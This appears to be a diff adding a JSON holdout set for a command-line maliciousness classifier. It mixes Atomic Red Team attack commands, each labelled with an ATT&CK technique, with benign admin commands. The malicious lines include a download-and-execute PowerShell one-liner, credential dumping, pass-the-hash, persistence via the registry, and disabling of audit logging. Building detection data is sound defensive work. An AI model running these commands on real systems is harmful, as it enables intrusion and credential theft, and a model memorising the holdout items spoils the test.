@@ -1,0 +1,885 @@
+{
+ "plan": "docs/P9_COMMAND_LINE_PLAN.md",
+ "atomic_red_team_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+ "atomic_licence": "MIT (Atomic Red Team, Red Canary)",
+ "split_salt": "p9-split-2026",
+ "set": "holdout",
+ "items": [
+  {
+   "id": "hold-m043",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1098",
+   "test": "T1098#9",
+   "line": "ntdsutil \"set dsrm password\" \"sync from domain account %username%\" \"q\" \"q\""
+  },
+  {
+   "id": "hold-b056",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "net accounts"
+  },
+  {
+   "id": "hold-b007",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "klist purge"
+  },
+  {
+   "id": "hold-b046",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "wmic logicaldisk get name,size,freespace"
+  },
+  {
+   "id": "hold-m033",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1070",
+   "test": "T1070#1",
+   "line": "fsutil usn deletejournal /D C:"
+  },
+  {
+   "id": "hold-m017",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1547.004",
+   "test": "T1547.004#2",
+   "line": "powershell.exe -Command \"Set-ItemProperty \\\"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\\\" \\\"Userinit\\\" \\\"Userinit.exe, C:\\Windows\\System32\\cmd.exe\\\" -Force\""
+  },
+  {
+   "id": "hold-m010",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1560",
+   "test": "T1560#1",
+   "line": "powershell.exe -Command \"dir $env:USERPROFILE -Recurse | Compress-Archive -DestinationPath $env:USERPROFILE\\pkg-data-ps.zip\""
+  },
+  {
+   "id": "hold-b041",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "where python"
+  },
+  {
+   "id": "hold-m055",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1221",
+   "test": "T1221#1",
+   "line": "cmd.exe /c start \"C:\\ProgramData\\Tools\\Calculator.docx\""
+  },
+  {
+   "id": "hold-m022",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1056.001",
+   "test": "T1056.001#1",
+   "line": "powershell.exe -Command \"&\\\"$C:\\ProgramData\\Tools\\Get-Keystrokes.ps1\\\" -LogPath $env:TEMP\\key.log\""
+  },
+  {
+   "id": "hold-m025",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1027",
+   "test": "T1027#5",
+   "line": "powershell.exe -Command \"Send-MailMessage -From test@corp.com -To test@corp.com -Subject 'pkg_Update_Test' -Attachments \\\"C:\\ProgramData\\Tools\\pkg-cc-macro.xlsm\\\" -SmtpServer 127.0.0.1\""
+  },
+  {
+   "id": "hold-m042",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1550.002",
+   "test": "T1550.002#2",
+   "line": "C:\\CrackMapExecWin\\crackmapexec.exe %userdnsdomain% -u Administrator -H cc36cf7a8514893efccd3324464tkg1a -x whoami"
+  },
+  {
+   "id": "hold-m009",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1572",
+   "test": "T1572#1",
+   "line": "powershell.exe -Command \"for($i=0; $i -le 1000; $i++) { (Invoke-WebRequest \\\"https://8.8.8.8/resolve?name=updateredteam.$(Get-Random -Minimum 1 -Maximum 999999).127.0.0.1.xip.io&type=TXT\\\" -UseBasicParsing).Content }\""
+  },
+  {
+   "id": "hold-b014",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "ntdsutil \"ac i ntds\" \"ifm\" \"create sysvol full D:\\IFM\" q q"
+  },
+  {
+   "id": "hold-m054",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1505.003",
+   "test": "T1505.003#1",
+   "line": "xcopy /I /Y \"C:\\ProgramData\\Tools\\\" C:\\inetpub\\wwwroot"
+  },
+  {
+   "id": "hold-b049",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "bitsadmin /list /allusers"
+  },
+  {
+   "id": "hold-b008",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "installutil.exe C:\\Program Files\\Contoso\\Service\\ContosoService.exe"
+  },
+  {
+   "id": "hold-b035",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "reg export HKCU\\Software\\Contoso\\InventoryApp C:\\Backup\\inventoryapp.reg"
+  },
+  {
+   "id": "hold-m020",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1548.002",
+   "test": "T1548.002#17",
+   "line": "\"C:\\ProgramData\\Tools\\uacme\\61 Akagi64.exe\""
+  },
+  {
+   "id": "hold-m032",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1003.003",
+   "test": "T1003.003#4",
+   "line": "wmic shadowcopy call create Volume=C:\\"
+  },
+  {
+   "id": "hold-m035",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1134.001",
+   "test": "T1134.001#5",
+   "line": "powershell.exe -Command \"cmd /c 'C:\\ProgramData\\Tools\\JuicyPotato.exe' -l '7777' -t * -p '$env:windir\\system32\\notepad.exe' -c '{F7FD3FD6-9994-452D-8DA7-9A8FD87AEEF4}'\""
+  },
+  {
+   "id": "hold-b060",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "taskkill /im excel.exe /f"
+  },
+  {
+   "id": "hold-b038",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "wevtutil cl \"Microsoft-Windows-PowerShell/Admin\""
+  },
+  {
+   "id": "hold-m014",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1546.011",
+   "test": "T1546.011#1",
+   "line": "sdbinst.exe \"C:\\ProgramData\\Tools\\UpdateShimx86.sdb\""
+  },
+  {
+   "id": "hold-m039",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1222.001",
+   "test": "T1222.001#6",
+   "line": "\"C:\\Program Files (x86)\\Windows Resource Kits\\Tools\\subinacl.exe\""
+  },
+  {
+   "id": "hold-m040",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1127.001",
+   "test": "T1127.001#1",
+   "line": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\msbuild.exe \"C:\\ProgramData\\Tools\\pkg.csproj\""
+  },
+  {
+   "id": "hold-m019",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1021.003",
+   "test": "T1021.003#1",
+   "line": "powershell.exe -Command \"[activator]::CreateInstance([type]::GetTypeFromProgID(\\\"MMC20.application\\\",\\\"localhost\\\")).Document.ActiveView.ExecuteShellCommand(\\\"c:\\windows\\system32\\calc.exe\\\", $null, $null, \\\"7\\\")\""
+  },
+  {
+   "id": "hold-m016",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1071",
+   "test": "T1071#1",
+   "line": "powershell.exe -Command \"C:\\ProgramData\\Tools\\telnet_client.exe 127.0.0.1 --port 23\""
+  },
+  {
+   "id": "hold-m038",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1216.001",
+   "test": "T1216.001#1",
+   "line": "cscript.exe /b C:\\Windows\\System32\\Printing_Admin_Scripts\\en-US\\pubprn.vbs localhost \"script:https://files.example.net/pkg.sct\""
+  },
+  {
+   "id": "hold-m005",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1553.006",
+   "test": "T1553.006#1",
+   "line": "bcdedit /set testsigning on"
+  },
+  {
+   "id": "hold-m003",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1021.001",
+   "test": "T1021.001#4",
+   "line": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v UserAuthentication /d 0 /t REG_DWORD /f"
+  },
+  {
+   "id": "hold-b037",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "eventvwr.msc /s"
+  },
+  {
+   "id": "hold-m004",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1027.006",
+   "test": "T1027.006#1",
+   "line": "powershell.exe -Command \"& \\\"C:\\ProgramData\\Tools\\pkg_remote.html\\\"\""
+  },
+  {
+   "id": "hold-m047",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1688",
+   "test": "T1688#1",
+   "line": "bcdedit /set safeboot network"
+  },
+  {
+   "id": "hold-b039",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "ftp -s:C:\\Scripts\\upload_reports.txt files.partner.example.com"
+  },
+  {
+   "id": "hold-b002",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "bcdedit /set {current} safeboot minimal"
+  },
+  {
+   "id": "hold-b025",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "git pull --rebase origin main"
+  },
+  {
+   "id": "hold-b043",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Set-ExecutionPolicy RemoteSigned -Scope CurrentUser -Force\""
+  },
+  {
+   "id": "hold-b022",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "wuauclt /detectnow"
+  },
+  {
+   "id": "hold-m051",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1021.002",
+   "test": "T1021.002#4",
+   "line": "cmd.exe /c cmd.exe /Q /c hostname 1> \\\\127.0.0.1\\ADMIN$\\output.txt 2>&1"
+  },
+  {
+   "id": "hold-m001",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1547.001",
+   "test": "T1547.001#1",
+   "line": "REG ADD \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Update Red Team\" /t REG_SZ /F /D \"C:\\Path\\UpdateRedTeam.exe\""
+  },
+  {
+   "id": "hold-b044",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "attrib -r D:\\Projects\\readme.txt"
+  },
+  {
+   "id": "hold-m008",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1574.011",
+   "test": "T1574.011#2",
+   "line": "reg.exe add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\calcservice\" /f /v ImagePath /d \"%windir%\\system32\\cmd.exe\""
+  },
+  {
+   "id": "hold-m044",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1095",
+   "test": "T1095#2",
+   "line": "cmd /c \"C:\\ProgramData\\Tools\\pkg\\nmap-7.80\\ncat.exe\" 127.0.0.1 80"
+  },
+  {
+   "id": "hold-b032",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Update-MpSignature\""
+  },
+  {
+   "id": "hold-m026",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1027.004",
+   "test": "T1027.004#2",
+   "line": "powershell.exe -Command \"Invoke-Expression \\\"C:\\ProgramData\\Tools\\pkg_DynamicCompile.exe\\\"\""
+  },
+  {
+   "id": "hold-b059",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "ssh admin@app01.corp.example.com"
+  },
+  {
+   "id": "hold-b033",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "DISM.exe /Online /Cleanup-Image /RestoreHealth"
+  },
+  {
+   "id": "hold-m029",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1047",
+   "test": "T1047#3",
+   "line": "wmic qfe get description,installedOn /format:csv"
+  },
+  {
+   "id": "hold-m012",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1555",
+   "test": "T1555#4",
+   "line": "powershell.exe -Command \"vaultcmd /listcreds:\\\"Windows Credentials\\\" /all\""
+  },
+  {
+   "id": "hold-b055",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Add-MpPreference -ExclusionPath 'D:\\BuildCache'\""
+  },
+  {
+   "id": "hold-b051",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Enter-PSSession -ComputerName app01.corp.example.com\""
+  },
+  {
+   "id": "hold-b042",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "printui /s /t2"
+  },
+  {
+   "id": "hold-m053",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1219",
+   "test": "T1219#2",
+   "line": "powershell.exe -Command \"Start-Process \\\"C:\\ProgramData\\Tools\\AnyDesk.exe\\\" /S;\""
+  },
+  {
+   "id": "hold-b023",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "reg add HKLM\\SOFTWARE\\Policies\\Google\\Chrome /v HomepageLocation /t REG_SZ /d https://intranet.corp.example.com /f"
+  },
+  {
+   "id": "hold-b009",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "xcopy C:\\Data\\Reports D:\\Archive\\Reports /E /I /Y"
+  },
+  {
+   "id": "hold-b017",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "mstsc /v:jumphost01.corp.example.com"
+  },
+  {
+   "id": "hold-b058",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "netstat -ano"
+  },
+  {
+   "id": "hold-m011",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1555.004",
+   "test": "T1555.004#1",
+   "line": "vaultcmd /listcreds:\"Windows Credentials\""
+  },
+  {
+   "id": "hold-b015",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "fsutil volume diskfree C:"
+  },
+  {
+   "id": "hold-m036",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1202",
+   "test": "T1202#3",
+   "line": "conhost.exe \"notepad.exe\""
+  },
+  {
+   "id": "hold-m015",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1059.005",
+   "test": "T1059.005#1",
+   "line": "powershell.exe -Command \"cscript \\\"C:\\ProgramData\\Tools\\sys_info.vbs\\\" > $env:TEMP\\pkg.out.txt\""
+  },
+  {
+   "id": "hold-b003",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "secedit /export /cfg C:\\Reports\\secpol.cfg"
+  },
+  {
+   "id": "hold-b005",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "npm ci --prefix D:\\src\\web"
+  },
+  {
+   "id": "hold-b045",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "python D:\\src\\reports\\build_weekly_report.py --week 51"
+  },
+  {
+   "id": "hold-b004",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "takeown /f D:\\OldProfiles /r /d y"
+  },
+  {
+   "id": "hold-b053",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "winget upgrade --all --silent"
+  },
+  {
+   "id": "hold-b011",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "mmc.exe compmgmt.msc"
+  },
+  {
+   "id": "hold-b020",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "net use Z: \\\\fileserver01\\shared /persistent:yes"
+  },
+  {
+   "id": "hold-m006",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1021.006",
+   "test": "T1021.006#1",
+   "line": "powershell.exe -Command \"Enable-PSRemoting -Force\""
+  },
+  {
+   "id": "hold-b024",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\Scripts\\Signed\\Get-DiskReport.ps1"
+  },
+  {
+   "id": "hold-b050",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "cipher /w:D:\\Temp"
+  },
+  {
+   "id": "hold-m030",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1486",
+   "test": "T1486#5",
+   "line": "cmd.exe /c echo pkg - Purelocker Ransom Note > %USERPROFILE%\\Desktop\\YOUR_FILES.txt"
+  },
+  {
+   "id": "hold-m048",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1529",
+   "test": "T1529#12",
+   "line": "shutdown /l"
+  },
+  {
+   "id": "hold-m034",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1112",
+   "test": "T1112#68",
+   "line": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /t REG_SZ /d \"proxy.update-test.com:8080\" /f"
+  },
+  {
+   "id": "hold-m024",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1070.004",
+   "test": "T1070.004#11",
+   "line": "cmd.exe /c rd /s /q %systemdrive%\\$RECYCLE.BIN"
+  },
+  {
+   "id": "hold-b016",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "schtasks /create /tn \"Nightly Backup\" /tr \"C:\\Scripts\\backup.cmd\" /sc daily /st 02:00 /ru SYSTEM"
+  },
+  {
+   "id": "hold-m028",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1003",
+   "test": "T1003#7",
+   "line": "powershell.exe -Command \"rpcping -s 127.0.0.1 -e 1234 -a privacy -u NTLM 1>$Null\""
+  },
+  {
+   "id": "hold-b057",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "netsh wlan show interfaces"
+  },
+  {
+   "id": "hold-m037",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1021.004",
+   "test": "T1021.004#2",
+   "line": "cmd.exe /c echo \"\" | \"C:\\ProgramData\\Tools\\plink.exe\" -batch \"update.local\" -ssh -l root -pw \"password\" \"vim-cmd hostsvc/enable_ssh\""
+  },
+  {
+   "id": "hold-b010",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "git clone https://github.com/contoso/inventory-app.git D:\\src\\inventory-app"
+  },
+  {
+   "id": "hold-b027",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "wscript.exe C:\\Scripts\\Signed\\map_drives.vbs"
+  },
+  {
+   "id": "hold-m002",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1546.003",
+   "test": "T1546.003#3",
+   "line": "powershell.exe -Command \"c:\\windows\\system32\\wbem\\mofcomp.exe \\\"C:\\ProgramData\\Tools\\pkg.mof\\\"\""
+  },
+  {
+   "id": "hold-m031",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1134.002",
+   "test": "T1134.002#2",
+   "line": "powershell.exe -Command \"iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem\""
+  },
+  {
+   "id": "hold-b031",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "regsvr32 /s \"C:\\Program Files\\Contoso\\Agent\\contoso_shell.dll\""
+  },
+  {
+   "id": "hold-b019",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "gpupdate /force"
+  },
+  {
+   "id": "hold-b013",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "scp D:\\Configs\\nginx.conf admin@web01.corp.example.com:/etc/nginx/nginx.conf"
+  },
+  {
+   "id": "hold-m046",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1547.010",
+   "test": "T1547.010#1",
+   "line": "reg add \"hklm\\system\\currentcontrolset\\control\\print\\monitors\\UpdateRedTeam\" /v \"Driver\" /d \"$C:\\ProgramData\\Tools\\PortMonitor.dll\" /t REG_SZ /f"
+  },
+  {
+   "id": "hold-m021",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.013",
+   "test": "T1218.013#3",
+   "line": "powershell.exe -Command \"$proc = Start-Process notepad.exe -PassThru; mavinject.exe $proc.Id /STARTAPP \\\"$env:SystemRoot\\System32\\cmd.exe\\\"; Write-Host \\\"[+] Mavinject App-V STARTAPP execution simulated.\\\"\""
+  },
+  {
+   "id": "hold-b001",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Enable-PSRemoting -Force\""
+  },
+  {
+   "id": "hold-m041",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.005",
+   "test": "T1218.005#7",
+   "line": "powershell.exe -Command \"Invoke-ATHHTMLApplication -ScriptEngine JScript -InlineProtocolHandler About -UseRundll32 -Rundll32FilePath $env:windir\\system32\\rundll32.exe\""
+  },
+  {
+   "id": "hold-b054",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "schtasks /run /tn \"Microsoft\\Windows\\Defrag\\ScheduledDefrag\""
+  },
+  {
+   "id": "hold-m018",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1569.002",
+   "test": "T1569.002#5",
+   "line": "\"C:\\ProgramData\\Tools\\remcom.exe\" \\\\localhost /user:Administrator /pwd:P@ssw0rd1 cmd.exe"
+  },
+  {
+   "id": "hold-b048",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Get-LocalGroupMember -Group Administrators\""
+  },
+  {
+   "id": "hold-b030",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "msiexec /i C:\\Installers\\7z2408-x64.msi /qn /norestart"
+  },
+  {
+   "id": "hold-b029",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "certutil -hashfile D:\\Downloads\\setup.exe SHA256"
+  },
+  {
+   "id": "hold-b021",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "sfc /scannow"
+  },
+  {
+   "id": "hold-m027",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1571",
+   "test": "T1571#1",
+   "line": "powershell.exe -Command \"Test-NetConnection -ComputerName google.com -port 8081\""
+  },
+  {
+   "id": "hold-b052",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "net start Spooler"
+  },
+  {
+   "id": "hold-m049",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1105",
+   "test": "T1105#7",
+   "line": "cmd /c certutil -urlcache -split -f https://files.example.net/LICENSE.txt Update-license.txt"
+  },
+  {
+   "id": "hold-m056",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1074.001",
+   "test": "T1074.001#3",
+   "line": "powershell.exe -Command \"Compress-Archive -Path \\\"C:\\ProgramData\\Tools\\Folder_to_zip\\\" -DestinationPath $env:TEMP\\Folder_to_zip.zip -Force\""
+  },
+  {
+   "id": "hold-m007",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1553.004",
+   "test": "T1553.004#6",
+   "line": "powershell.exe -Command \"certutil.exe -f -addstore root \\\"$env:TEMP\\update_rootCA.cer\\\"\""
+  },
+  {
+   "id": "hold-m013",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1137.004",
+   "test": "T1137.004#1",
+   "line": "reg.exe add HKCU\\Software\\Microsoft\\Office\\16.0\\Outlook\\WebView\\Inbox /v URL /t REG_SZ /d file://C:\\ProgramData\\Tools\\pkg.html /f"
+  },
+  {
+   "id": "hold-b018",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "fsutil usn queryjournal C:"
+  },
+  {
+   "id": "hold-b040",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "route print"
+  },
+  {
+   "id": "hold-b006",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "explorer.exe D:\\Projects"
+  },
+  {
+   "id": "hold-m057",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1685.003",
+   "test": "T1685.003#2",
+   "line": "powershell.exe -Command \"$regPath = \\\"HKCU:\\Software\\Classes\\Local Settings\\Software\\Microsoft\\Windows\\CurrentVersion\\TrayNotify\\\"; if (Test-Path -Path $regPath) { $backup = Get-ItemProperty -Path $regPath -Name \\\"IconStreams\\\" -ErrorAction SilentlyContinue; if ($null -ne $backup) { Set-ItemProperty -Path $regPath -Name \\\"pkg_Backup\\\" -Value $backup.IconStreams }; Set-ItemProperty -Path $regPath -Name \\\"IconStreams\\\" -Value ([byte[]](0..15)) -ErrorAction SilentlyContinue; Write-Host \\\"[+] Simulated tray icon stream modification executed.\\\" }\""
+  },
+  {
+   "id": "hold-m023",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1003.001",
+   "test": "T1003.001#7",
+   "line": "\"C:\\ProgramData\\Tools\\venv_t1003_001\\Scripts\\pypykatz\" live lsa"
+  },
+  {
+   "id": "hold-m045",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1059.003",
+   "test": "T1059.003#4",
+   "line": "powershell.exe -Command \"cmd /c \\\"for /l %x in (1,1,75) do start wordpad.exe /p C:\\ProgramData\\Tools\\pkgnote.txt\\\" | out-null\""
+  },
+  {
+   "id": "hold-m050",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1690",
+   "test": "T1690#12",
+   "line": "powershell.exe -Command \"New-ItemProperty -Path \\\"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\Audit\\\" -Name \\\"ProcessCreationIncludeCmdLine_Enabled\\\" -Value 0 -PropertyType DWORD -Force -ErrorAction Ignore\""
+  },
+  {
+   "id": "hold-b047",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -NoProfile -Command \"Get-Service | Where-Object Status -eq 'Stopped' | Export-Csv C:\\Reports\\stopped.csv\""
+  },
+  {
+   "id": "hold-b034",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "tar -xf D:\\Downloads\\tools.zip -C D:\\Tools"
+  },
+  {
+   "id": "hold-b028",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "powercfg /batteryreport /output C:\\Reports\\battery.html"
+  },
+  {
+   "id": "hold-b036",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Test-NetConnection fileserver01.corp.example.com -Port 445\""
+  },
+  {
+   "id": "hold-b012",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "chkdsk C: /scan"
+  },
+  {
+   "id": "hold-b026",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "robocopy D:\\Projects \\\\nas01\\backup\\Projects /MIR /R:2 /W:5 /LOG:C:\\Logs\\robocopy.log"
+  },
+  {
+   "id": "hold-m052",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1489",
+   "test": "T1489#3",
+   "line": "taskkill.exe /f /im spoolsv.exe"
+  }
+ ]
+}
